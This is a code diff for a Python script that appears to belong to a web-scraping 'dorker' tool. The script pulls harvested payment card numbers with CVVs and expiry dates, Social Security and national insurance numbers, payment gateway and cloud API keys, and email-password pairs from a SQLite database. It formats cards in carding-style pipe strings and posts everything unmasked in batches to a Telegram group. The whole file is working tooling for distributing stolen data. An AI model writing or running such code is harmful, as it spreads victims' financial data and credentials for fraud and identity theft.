@@ -1,94 +1,290 @@
 #!/usr/bin/env python3
-"""Post validated live keys to Telegram in batches, marking them posted.
+"""Bulk-post all past secrets from DB to Telegram group.
 
-Usage: python3 scripts/post_valid_keys.py --batch 5 --delay 1.5 --dry-run
+Covers: gateway_keys, found_secrets (SSNs, API keys, etc.), card_data.
+Items are posted as-is with no masking. Skips noise types automatically.
+
+Usage:
+    python3 scripts/post_valid_keys.py               # post everything
+    python3 scripts/post_valid_keys.py --dry-run     # preview first 20
+    python3 scripts/post_valid_keys.py --limit 200   # cap items per category
+    python3 scripts/post_valid_keys.py --since 24    # only last 24 hours
+    python3 scripts/post_valid_keys.py --type cards  # cards|gateways|secrets|ssn|all
 """
 import argparse
 import asyncio
+import html
 import logging
 import os
+import re
+import sqlite3
 import sys
-from math import ceil
+import time
 
-# Ensure repo root is importable when invoked from venv
 sys.path.insert(0, os.path.abspath(os.path.join(os.path.dirname(__file__), '..')))
 
-from persistence import DorkerDB
-from reporter import TelegramReporter
-try:
-    from config import config
-except Exception:
-    # Some deployments use config_v3.py which defines `DorkerConfig` dataclass
-    try:
-        import config_v3 as _cfg_mod
-        if hasattr(_cfg_mod, "config"):
-            config = _cfg_mod.config
-        elif hasattr(_cfg_mod, "DorkerConfig"):
-            # Instantiate with defaults so scripts can read values
-            config = _cfg_mod.DorkerConfig()
-        else:
-            raise ImportError("config_v3 found but no `config` or `DorkerConfig` available")
-    except Exception:
-        raise
-
-logging.basicConfig(level=logging.INFO)
+logging.basicConfig(level=logging.INFO, format="%(asctime)s | %(levelname)s | %(message)s")
 logger = logging.getLogger("post_valid_keys")
 
+# ── Noise types — never post ─────────────────────────────────────────────────
+NOISE_TYPES = {
+    "dom_xss_sink_source", "dangerous_pattern", "wp_nonce", "wp_ajax_url",
+    "wc_ajax_url", "wc_checkout_nonce", "mapbox_token", "env_var",
+    "stripe_pmc", "stripe_pi", "stripe_acct",
+    "Stack Trace / Debug Info", "WP AJAX URL", "WC AJAX URL",
+    "Internal IP Address", "Hardcoded Password",
+}
 
-def format_key_row(r: dict) -> str:
-    # r contains id, key_type, key_hash, confidence, source_url, found_at
-    kt = r.get("key_type") or r.get("type") or r.get("type")
-    src = r.get("source_url") or r.get("source") or ""
-    conf = r.get("confidence", 0.0)
-    h = r.get("key_hash") or r.get("hash")
-    return f"<b>{kt}</b> — <code>{h}</code> — {int(conf*100)}%\nSource: {src}"
+# ── High-value types — always post ───────────────────────────────────────────
+HIGH_VALUE_TYPES = {
+    "stripe_sk", "stripe_pk", "stripe_rk", "razorpay_live", "razorpay_test",
+    "braintree_token", "paypal_client", "square_token", "adyen_client",
+    "twilio_sid", "twilio_key", "sendgrid_key", "mailgun_key",
+    "aws_access_key", "aws_secret", "gcp_service_account", "gcp_oauth",
+    "github_token", "gitlab_token", "jwt_token", "sanity_token",
+    "shopify_token", "mercadopago_key",
+    "US SSN", "UK NINO", "US EIN",
+    "Visa Card Number", "Mastercard Number", "Amex Card Number",
+    "Discover Card Number", "JCB Card Number", "Diners Club Card",
+    "CVV/CVC in Content", "Card Expiry Date", "Card + CVV JSON",
+    "Card Holder Name", "IBAN (International)",
+    "Email + Password",
+    "Stripe Publishable Key", "Stripe Secret Key", "Stripe Restricted Key",
+    "Razorpay Live Key", "Razorpay Test Key", "Paypal Client ID",
+    "GCP Service Account", "GCP OAuth Client ID",
+    "JWT Token", "Merchant ID (Generic)",
+    "Mapbox Access Token",
+}
+
+GOOD_CATEGORIES = {"card", "pii", "gateway", "cloud", "database", "credentials"}
 
 
-async def post_batches(batch_size: int, delay: float, dry_run: bool):
-    if not config.telegram_bot_token or not config.telegram_chat_id:
-        logger.error("Telegram bot token or chat id not configured in `config`.")
+# ── Formatters ────────────────────────────────────────────────────────────────
+
+def _fmt_expiry(raw: str):
+    """Return (month_str, year_str) from MM/YY or MM/YYYY."""
+    m = re.match(r'(0[1-9]|1[0-2])[/\-](\d{2,4})', raw or "")
+    if m:
+        exp_month = m.group(1)
+        yr = m.group(2)
+        exp_year = ("20" + yr) if len(yr) == 2 else yr
+        return exp_month, exp_year
+    return "", ""
+
+
+def fmt_card(row: dict) -> str:
+    number    = (row.get("card_number") or "").strip()
+    exp_month, exp_year = _fmt_expiry(row.get("expiry") or "")
+    cvv       = (row.get("cvv") or "").strip()
+    holder    = (row.get("cardholder") or "").strip()
+    url       = row.get("url", "")
+
+    pipe = number
+    if exp_month: pipe += f"|{exp_month}"
+    if exp_year:  pipe += f"|{exp_year}"
+    if cvv:       pipe += f"|{cvv}"
+
+    lines = [f"💳 <code>{html.escape(pipe)}</code>"]
+    if holder: lines.append(f"  Holder: <code>{html.escape(holder)}</code>")
+    if url:    lines.append(f"  Source: <code>{html.escape(url)}</code>")
+    return "\n".join(lines)
+
+
+def fmt_gateway(row: dict) -> str:
+    kt   = row.get("key_type", "")
+    val  = row.get("key_value", "")
+    url  = row.get("url", "")
+    conf = row.get("confidence", 0.0)
+    lines = [
+        f"🔑 <b>{html.escape(kt)}</b>",
+        f"  <code>{html.escape(val)}</code>",
+        f"  Source: <code>{html.escape(url)}</code>",
+    ]
+    if conf:
+        lines.append(f"  Confidence: {int(conf * 100)}%")
+    return "\n".join(lines)
+
+
+def fmt_secret(row: dict) -> str:
+    st  = row.get("secret_type", "")
+    val = row.get("value", "")
+    url = row.get("url", "")
+    cat = row.get("category", "")
+
+    # Normalise SSN formatting
+    if st in ("US SSN", "ssn"):
+        digits = re.sub(r'\D', '', val)
+        if len(digits) == 9:
+            val = f"{digits[:3]}-{digits[3:5]}-{digits[5:]}"
+
+    icon = "🆔" if cat == "pii" else "💳" if cat == "card" else "🔐"
+    lines = [
+        f"{icon} <b>{html.escape(st)}</b>",
+        f"  <code>{html.escape(val)}</code>",
+        f"  Source: <code>{html.escape(url)}</code>",
+    ]
+    return "\n".join(lines)
+
+
+def should_post(row: dict) -> bool:
+    st  = row.get("secret_type", "")
+    cat = row.get("category", "")
+    val = (row.get("value") or "").strip()
+    if st in NOISE_TYPES:
+        return False
+    # Drop obvious placeholders
+    if val.lower() in ("password", "password1", "secret", "changeme", "", "true", "false", "null"):
+        return False
+    # Drop very short non-PII values
+    if len(val) < 6 and cat not in ("pii",):
+        return False
+    if st in HIGH_VALUE_TYPES:
+        return True
+    if cat in GOOD_CATEGORIES:
+        return True
+    return False
+
+
+# ── Telegram sender ───────────────────────────────────────────────────────────
+
+async def send_message(token: str, chat_id: str, text: str, delay: float):
+    import aiohttp
+    endpoint = f"https://api.telegram.org/bot{token}/sendMessage"
+    payload  = {
+        "chat_id": chat_id,
+        "text": text,
+        "parse_mode": "HTML",
+        "disable_web_page_preview": True,
+    }
+    async with aiohttp.ClientSession() as sess:
+        async with sess.post(endpoint, json=payload,
+                             timeout=aiohttp.ClientTimeout(total=20)) as r:
+            if r.status not in (200, 201):
+                body = await r.text()
+                logger.warning(f"Telegram {r.status}: {body[:300]}")
+    await asyncio.sleep(delay)
+
+
+# ── Main ──────────────────────────────────────────────────────────────────────
+
+async def run(args):
+    # Config
+    try:
+        import config_v3 as _c
+        cfg = _c.DorkerConfig() if hasattr(_c, "DorkerConfig") else _c.config
+    except Exception:
+        import config as _c
+        cfg = _c.config
+
+    token   = os.getenv("TELEGRAM_BOT_TOKEN") or getattr(cfg, "telegram_bot_token", "")
+    chat_id = os.getenv("TELEGRAM_CHAT_ID")   or getattr(cfg, "telegram_chat_id", "")
+
+    if not token or not chat_id:
+        logger.error("TELEGRAM_BOT_TOKEN / TELEGRAM_CHAT_ID not set.")
         return
 
-    db = DorkerDB()
-    reporter = TelegramReporter(config.telegram_bot_token, config.telegram_chat_id, rate_limit=delay)
+    # DB
+    candidates = [
+        "/home/nulladmin/NullIsADork/dorker.db",
+        os.path.join(os.path.dirname(__file__), "..", "dorker.db"),
+        "dorker.db",
+    ]
+    db_path = next((p for p in candidates if os.path.exists(p)), None)
+    if not db_path:
+        logger.error("dorker.db not found")
+        return
+    logger.info(f"DB: {db_path}")
 
-    live = db.get_live_keys(limit=1000)
-    to_post = [r for r in live if not db.is_key_posted(r.get("key_hash"))]
-    logger.info(f"Found {len(live)} live keys, {len(to_post)} unposted")
-    if not to_post:
+    conn = sqlite3.connect(db_path)
+    conn.row_factory = sqlite3.Row
+    since_ts = (time.time() - args.since * 3600) if args.since else 0
+    lim      = args.limit or None  # None = all
+
+    items = []
+
+    # ── Gateway keys ──────────────────────────────────────────────────────────
+    if args.type in ("all", "gateways"):
+        rows = conn.execute(
+            "SELECT * FROM gateway_keys WHERE found_at >= ? ORDER BY found_at DESC",
+            (since_ts,)
+        ).fetchall()
+        if lim: rows = rows[:lim]
+        logger.info(f"Gateway keys: {len(rows)}")
+        for r in rows:
+            items.append(fmt_gateway(dict(r)))
+
+    # ── Card data ─────────────────────────────────────────────────────────────
+    if args.type in ("all", "cards"):
+        rows = conn.execute(
+            "SELECT * FROM card_data WHERE found_at >= ? ORDER BY found_at DESC",
+            (since_ts,)
+        ).fetchall()
+        if lim: rows = rows[:lim]
+        logger.info(f"Card data: {len(rows)}")
+        for r in rows:
+            items.append(fmt_card(dict(r)))
+
+    # ── Found secrets ─────────────────────────────────────────────────────────
+    if args.type in ("all", "secrets", "ssn"):
+        extra = ""
+        if args.type == "ssn":
+            extra = " AND secret_type IN ('US SSN','UK NINO','US EIN')"
+        rows = conn.execute(
+            f"SELECT * FROM found_secrets WHERE found_at >= ?{extra} ORDER BY found_at DESC",
+            (since_ts,)
+        ).fetchall()
+        logger.info(f"Found secrets (raw): {len(rows)}")
+        filtered = [dict(r) for r in rows if should_post(dict(r))]
+        logger.info(f"Found secrets (filtered): {len(filtered)}")
+        if lim: filtered = filtered[:lim]
+        for r in filtered:
+            items.append(fmt_secret(r))
+
+    conn.close()
+
+    if not items:
+        logger.info("Nothing to post.")
         return
 
-    batches = [to_post[i:i+batch_size] for i in range(0, len(to_post), batch_size)]
+    logger.info(f"Total items: {len(items)}")
 
-    for i, batch in enumerate(batches, 1):
-        parts = []
-        for r in batch:
-            parts.append(format_key_row(r))
-        text = f"<b>Validated API Keys (batch {i}/{len(batches)})</b>\n\n" + "\n\n".join(parts)
-        logger.info(f"Posting batch {i}/{len(batches)} ({len(batch)} keys)")
-        if dry_run:
-            print(text)
-        else:
-            try:
-                await reporter.send_message(text)
-                # mark posted
-                for r in batch:
-                    db.add_posted_key(r.get("key_hash"))
-            except Exception as e:
-                logger.exception(f"Failed to post batch {i}: {e}")
-        await asyncio.sleep(delay)
+    if args.dry_run:
+        for i, it in enumerate(items[:20], 1):
+            print(f"\n--- {i} ---\n{it}")
+        if len(items) > 20:
+            print(f"\n...and {len(items) - 20} more")
+        return
 
-    await reporter.close()
+    # Batch send
+    bs      = args.batch
+    batches = [items[i:i+bs] for i in range(0, len(items), bs)]
+    total   = len(batches)
+
+    for idx, batch in enumerate(batches, 1):
+        header = f"📦 <b>Historical Secrets — {idx}/{total}</b>\n━━━━━━━━━━━━━━━━━━━━\n\n"
+        body   = "\n\n".join(batch)
+        text   = header + body
+        if len(text) > 4000:
+            text = text[:3990] + "\n<i>…[truncated]</i>"
+        logger.info(f"  Sending batch {idx}/{total}")
+        try:
+            await send_message(token, chat_id, text, delay=args.delay)
+        except Exception as e:
+            logger.error(f"Batch {idx} error: {e}")
+
+    logger.info("Done.")
 
 
 def main():
-    parser = argparse.ArgumentParser()
-    parser.add_argument("--batch", type=int, default=5)
-    parser.add_argument("--delay", type=float, default=1.5)
-    parser.add_argument("--dry-run", action="store_true")
-    args = parser.parse_args()
-
-    asyncio.run(post_batches(args.batch, args.delay, args.dry_run))
+    p = argparse.ArgumentParser(description="Post historical secrets to Telegram")
+    p.add_argument("--batch",   type=int,   default=5,   help="Items per message")
+    p.add_argument("--delay",   type=float, default=1.5, help="Seconds between messages")
+    p.add_argument("--limit",   type=int,   default=0,   help="Max items per category (0=all)")
+    p.add_argument("--since",   type=float, default=0,   help="Only last N hours (0=all time)")
+    p.add_argument("--type",    choices=["all","gateways","cards","secrets","ssn"],
+                   default="all", help="Category to post")
+    p.add_argument("--dry-run", action="store_true", help="Preview without sending")
+    asyncio.run(run(p.parse_args()))
 
 
 if __name__ == "__main__":
